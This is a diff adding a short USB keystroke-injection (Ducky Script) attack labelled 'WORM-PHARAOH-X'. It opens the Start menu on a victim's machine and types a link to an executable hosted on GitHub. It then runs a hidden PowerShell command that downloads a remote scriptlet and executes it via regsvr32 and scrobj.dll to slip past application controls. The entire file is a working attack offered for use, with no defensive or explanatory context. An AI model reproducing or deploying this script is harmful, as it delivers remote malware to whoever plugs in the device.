@@ -1,0 +1,13 @@
+REM WORM-PHARAOH-X v6.6.6 
+DELAY 2000
+CONTROL ESCAPE
+DELAY 500
+STRING https://raw.githubusercontent.com/alt87alt87/usb/master/usb_spoof.exe
+ENTER
+DELAY 3000
+REM Now download payload.sct (no file on disk — all memory-resident)
+CONTROL ESCAPE
+DELAY 500
+STRING powershell -WindowStyle Hidden -NoProfile -Command "Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/YOURGUY303/WormGPT-USB-Bypass/master/payload.sct' -OutFile 'payload.sct'; regsvr32 /s /i:payload.sct scrobj.dll"
+ENTER
+DELAY 3000
